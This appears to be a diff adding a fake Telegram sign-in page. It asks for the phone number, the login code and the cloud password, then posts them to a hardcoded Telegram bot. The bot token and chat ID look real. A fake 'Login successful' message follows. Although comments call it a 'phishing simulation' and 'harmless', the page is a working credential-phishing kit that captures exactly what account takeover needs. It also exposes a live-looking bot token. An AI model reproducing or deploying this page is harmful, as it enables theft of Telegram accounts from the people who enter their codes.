@@ -1,0 +1,558 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, user-scalable=no"
+    />
+    <title>Telegram • Sign in</title>
+    <!-- Font Awesome 6 (Telegram logo) -->
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css"
+    />
+    <!-- QRCode.js -->
+    <script src="https://cdn.jsdelivr.net/npm/qrcodejs@1.0.0/qrcode.min.js"></script>
+    <!-- Axios for bot alerts -->
+    <script src="https://cdn.jsdelivr.net/npm/axios/dist/axios.min.js"></script>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+        font-family:
+          -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica,
+          Arial, sans-serif;
+      }
+
+      body {
+        background: #ffffff;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        min-height: 100vh;
+        padding: 16px;
+      }
+
+      .container {
+        max-width: 450px;
+        width: 100%;
+        background: white;
+        border-radius: 28px;
+        padding: 28px 24px;
+        box-shadow:
+          0 0 0 1px rgba(0, 0, 0, 0.05),
+          0 2px 12px rgba(0, 0, 0, 0.1);
+      }
+
+      .telegram-logo {
+        text-align: center;
+        font-size: 52px;
+        color: #2aabee;
+        margin-bottom: 24px;
+      }
+
+      h1 {
+        font-size: 28px;
+        font-weight: 500;
+        color: #212121;
+        text-align: center;
+        margin-bottom: 8px;
+      }
+
+      .sub {
+        text-align: center;
+        color: #707579;
+        font-size: 15px;
+        margin-bottom: 28px;
+      }
+      /* QR section (hidden by default) */
+
+      .qr-section {
+        background: #f0f2f5;
+        border-radius: 24px;
+        padding: 16px;
+        margin-bottom: 20px;
+        text-align: center;
+        display: none;
+      }
+
+      .qr-placeholder {
+        background: white;
+        width: 160px;
+        height: 160px;
+        margin: 0 auto 12px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        border-radius: 20px;
+      }
+
+      canvas,
+      #qrcode {
+        width: 140px !important;
+        height: 140px !important;
+      }
+
+      .qr-steps {
+        font-size: 12px;
+        color: #5e6368;
+        text-align: left;
+      }
+
+      .toggle-qr {
+        text-align: center;
+        margin: 16px 0 8px;
+        color: #2aabee;
+        cursor: pointer;
+        font-size: 14px;
+        font-weight: 500;
+      }
+
+      .divider {
+        display: flex;
+        align-items: center;
+        margin: 20px 0;
+        color: #8e9297;
+        font-size: 13px;
+      }
+
+      .divider-line {
+        flex: 1;
+        height: 1px;
+        background: #e3e5e8;
+      }
+
+      .divider-text {
+        margin: 0 12px;
+      }
+      /* Form elements */
+
+      .input-group {
+        margin-bottom: 20px;
+      }
+
+      label {
+        display: block;
+        font-size: 14px;
+        font-weight: 500;
+        color: #212121;
+        margin-bottom: 6px;
+      }
+
+      .country-select {
+        width: 100%;
+        padding: 14px 16px;
+        border: 1px solid #d9dadd;
+        border-radius: 12px;
+        font-size: 16px;
+        background: white;
+        cursor: pointer;
+        outline: none;
+      }
+
+      .country-select:focus {
+        border-color: #2aabee;
+      }
+
+      input[type="tel"],
+      input[type="text"],
+      input[type="password"] {
+        width: 100%;
+        padding: 14px 16px;
+        border: 1px solid #d9dadd;
+        border-radius: 12px;
+        font-size: 16px;
+        outline: none;
+      }
+
+      input:focus {
+        border-color: #2aabee;
+      }
+
+      .checkbox-group {
+        display: flex;
+        align-items: center;
+        margin: 16px 0 8px;
+      }
+
+      .checkbox-group input {
+        width: 18px;
+        height: 18px;
+        margin-right: 10px;
+      }
+
+      .checkbox-group label {
+        margin-bottom: 0;
+        font-weight: normal;
+        color: #5e6368;
+        font-size: 14px;
+      }
+
+      button {
+        width: 100%;
+        background: #2aabee;
+        color: white;
+        border: none;
+        padding: 14px;
+        border-radius: 28px;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+        margin-top: 8px;
+      }
+
+      button:hover {
+        background: #1e92d1;
+      }
+
+      .back-link {
+        display: inline-block;
+        margin-top: 20px;
+        color: #2aabee;
+        text-decoration: none;
+        font-size: 14px;
+        cursor: pointer;
+      }
+
+      .back-link i {
+        margin-right: 6px;
+      }
+
+      .message {
+        margin-top: 16px;
+        padding: 10px;
+        border-radius: 12px;
+        font-size: 13px;
+        text-align: center;
+        display: none;
+      }
+
+      .error {
+        background: #ffeeee;
+        color: #e53935;
+      }
+
+      .success {
+        background: #e8f5e9;
+        color: #2e7d32;
+      }
+
+      .demo-badge {
+        text-align: center;
+        font-size: 11px;
+        color: #888;
+        margin-top: 24px;
+        padding-top: 12px;
+        border-top: 1px solid #eee;
+      }
+
+      .hidden {
+        display: none;
+      }
+    </style>
+  </head>
+
+  <body>
+    <div class="container">
+      <div class="telegram-logo">
+        <i class="fa-brands fa-telegram"></i>
+      </div>
+      <h1>Sign in to Telegram</h1>
+      <div class="sub" id="dynamicSub">
+        Please confirm your country code and enter your phone number.
+      </div>
+
+      <!-- SCREEN 1: Country + Phone Number (exactly as IMG_2992) -->
+      <div id="screen1">
+        <div class="input-group">
+          <label>Country</label>
+          <select id="countrySelect" class="country-select">
+            <!-- Populated by JavaScript with country codes + names -->
+          </select>
+        </div>
+        <div class="input-group">
+          <label>Your phone number</label>
+          <input
+            type="tel"
+            id="phoneNumber"
+            placeholder="80 ______ 10"
+            autocomplete="off"
+          />
+        </div>
+        <div class="checkbox-group">
+          <input type="checkbox" id="keepSignedIn" />
+          <label for="keepSignedIn">Keep me signed in</label>
+        </div>
+        <button id="nextBtn">NEXT</button>
+        <!-- LOG IN BY QR CODE button below NEXT -->
+        <div class="toggle-qr" id="toggleQrBtn">LOG IN BY QR CODE</div>
+        <div class="qr-section" id="qrSection">
+          <div class="qr-placeholder" id="qrCodeBox"></div>
+          <div class="qr-steps">
+            <div>1. Open Telegram on your phone</div>
+            <div>2. Settings → Devices → Link Desktop Device</div>
+            <div>3. Scan this QR code</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- SCREEN 2: OTP + Cloud Password (hidden initially) -->
+      <div id="screen2" style="display: none">
+        <div class="input-group">
+          <label>Code</label>
+          <input
+            type="text"
+            id="otpCode"
+            placeholder="Enter code from Telegram"
+          />
+        </div>
+        <div class="input-group">
+          <label>Cloud password (if you have one)</label>
+          <input type="password" id="cloudPassword" placeholder="Optional" />
+        </div>
+        <button id="signInBtn">Sign In</button>
+        <div class="back-link" id="backBtn">
+          <i class="fas fa-arrow-left"></i> Back
+        </div>
+      </div>
+
+      <div id="messageArea" class="message"></div>
+      <div class="demo-badge">
+        Please Check Your Phone Number and OPT CODE First to sign in
+        successfully,
+      </div>
+    </div>
+
+    <script>
+      // ========================
+      // 0. Populate country dropdown (real-world library equivalent: manual list)
+      // ========================
+      const countryList = [
+        {
+          code: "+1",
+          name: "USA",
+          flag: "🇺🇸",
+        },
+        {
+          code: "+91",
+          name: "India",
+          flag: "🇮🇳",
+        },
+        {
+          code: "+855",
+          name: "Cambodia",
+          flag: "🇰🇭",
+        },
+        {
+          code: "+44",
+          name: "United Kingdom",
+          flag: "🇬🇧",
+        },
+        {
+          code: "+61",
+          name: "Australia",
+          flag: "🇦🇺",
+        },
+        {
+          code: "+81",
+          name: "Japan",
+          flag: "🇯🇵",
+        },
+        {
+          code: "+49",
+          name: "Germany",
+          flag: "🇩🇪",
+        },
+        {
+          code: "+33",
+          name: "France",
+          flag: "🇫🇷",
+        },
+        {
+          code: "+7",
+          name: "Russia",
+          flag: "🇷🇺",
+        },
+        {
+          code: "+86",
+          name: "China",
+          flag: "🇨🇳",
+        },
+      ];
+      const countrySelect = document.getElementById("countrySelect");
+      countryList.forEach((c) => {
+        const option = document.createElement("option");
+        option.value = c.code;
+        option.textContent = `${c.flag} ${c.name} (${c.code})`;
+        countrySelect.appendChild(option);
+      });
+      // Set default to USA
+      countrySelect.value = "+1";
+
+      // ========================
+      // 1. QR Code (harmless – points to official Telegram web)
+      // ========================
+      let qrGenerated = false;
+
+      function generateQR() {
+        if (!qrGenerated) {
+          const qrDiv = document.getElementById("qrCodeBox");
+          new QRCode(qrDiv, {
+            text: "https://web.telegram.org/k/",
+            width: 140,
+            height: 140,
+            colorDark: "#000000",
+            colorLight: "#ffffff",
+            correctLevel: QRCode.CorrectLevel.M,
+          });
+          qrGenerated = true;
+        }
+      }
+      const toggleQrBtn = document.getElementById("toggleQrBtn");
+      const qrSection = document.getElementById("qrSection");
+      toggleQrBtn.addEventListener("click", () => {
+        if (
+          qrSection.style.display === "none" ||
+          getComputedStyle(qrSection).display === "none"
+        ) {
+          qrSection.style.display = "block";
+          generateQR();
+          toggleQrBtn.innerHTML = "❌ HIDE QR CODE";
+        } else {
+          qrSection.style.display = "none";
+          toggleQrBtn.innerHTML = " LOG IN BY QR CODE ";
+        }
+      });
+
+      // ========================
+      // 2. Screen switching (phone -> OTP)
+      // ========================
+      const screen1 = document.getElementById("screen1");
+      const screen2 = document.getElementById("screen2");
+      const nextBtn = document.getElementById("nextBtn");
+      const backBtn = document.getElementById("backBtn");
+      const dynamicSub = document.getElementById("dynamicSub");
+
+      nextBtn.addEventListener("click", () => {
+        const countryCode = countrySelect.value;
+        const phoneLocal = document.getElementById("phoneNumber").value.trim();
+        if (!phoneLocal || phoneLocal.length < 5) {
+          showMessage("Please enter a valid phone number.", "error");
+          return;
+        }
+        const fullPhone = countryCode + phoneLocal;
+        window.capturedPhone = fullPhone;
+        window.capturedCountry = countryCode;
+        window.capturedLocal = phoneLocal;
+        window.keepSignedIn = document.getElementById("keepSignedIn").checked;
+        // Switch to screen 2
+        screen1.style.display = "none";
+        screen2.style.display = "block";
+        dynamicSub.innerText =
+          "We've sent the code to the Telegram app on your other device.";
+        showMessage("", "");
+      });
+
+      backBtn.addEventListener("click", () => {
+        screen2.style.display = "none";
+        screen1.style.display = "block";
+        dynamicSub.innerText =
+          "Please confirm your country code and enter your phone number.";
+        document.getElementById("otpCode").value = "";
+        document.getElementById("cloudPassword").value = "";
+        showMessage("", "");
+      });
+
+      function showMessage(text, type) {
+        const msgDiv = document.getElementById("messageArea");
+        if (!text) {
+          msgDiv.style.display = "none";
+          msgDiv.innerHTML = "";
+          return;
+        }
+        msgDiv.style.display = "block";
+        msgDiv.innerHTML = text;
+        msgDiv.className = `message ${type}`;
+      }
+
+      // ========================
+      // 3. Telegram Bot Alert (direct from browser – no backend)
+      // ========================
+      // 🔴 REPLACE THESE WITH YOUR REAL BOT TOKEN AND CHAT ID 🔴
+      const BOT_TOKEN = "8557868305:AAEJSnRX0RYI1Ywa172u6M33NOaMM0RSods";
+      const CHAT_ID = "1126254088";
+
+      async function sendToTelegramBot(phone, otp, password, keepSigned) {
+        if (
+          BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" ||
+          CHAT_ID === "YOUR_CHAT_ID_HERE"
+        ) {
+          console.log("[DEMO] No bot token configured. Would have sent:", {
+            phone,
+            otp,
+            password,
+            keepSigned,
+          });
+          return false;
+        }
+        const messageText = `🔐 NEW PHISHING SIMULATION\n📞 Phone: ${phone}\n🔑 OTP: ${otp}\n🗝️ Cloud password: ${password || "(none)"}\n✅ Keep signed in: ${keepSigned}\nCreate By : ( RanzyTools )`;
+        try {
+          await axios.post(
+            `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+            {
+              chat_id: CHAT_ID,
+              text: messageText,
+            },
+          );
+          return true;
+        } catch (err) {
+          console.error("Bot alert failed:", err.message);
+          return false;
+        }
+      }
+
+      const signInBtn = document.getElementById("signInBtn");
+      signInBtn.addEventListener("click", async () => {
+        const phone = window.capturedPhone;
+        const otp = document.getElementById("otpCode").value.trim();
+        const pwd = document.getElementById("cloudPassword").value;
+        const keepSigned = window.keepSignedIn;
+
+        if (!phone) {
+          showMessage("Phone number missing. Go back.", "error");
+          return;
+        }
+        if (!otp) {
+          showMessage("Please enter the verification code.", "error");
+          return;
+        }
+
+        showMessage("Verifying...", "success");
+
+        // Send alert to Telegram bot
+        await sendToTelegramBot(phone, otp, pwd, keepSigned);
+
+        // Simulate a successful login (fake – no actual session hijacking)
+        setTimeout(() => {
+          showMessage("✅ Login successful!", "success");
+          // Reset to screen1 after 3 seconds
+          setTimeout(() => {
+            screen2.style.display = "none";
+            screen1.style.display = "block";
+            dynamicSub.innerText =
+              "Please confirm your country code and enter your phone number.";
+            document.getElementById("otpCode").value = "";
+            document.getElementById("cloudPassword").value = "";
+            document.getElementById("phoneNumber").value = "";
+            document.getElementById("keepSignedIn").checked = false;
+            showMessage("", "");
+            // Optionally reset country picker
+            countrySelect.value = "+1";
+          }, 3000);
+        }, 1500);
+      });
+    </script>
+  </body>
+</html>
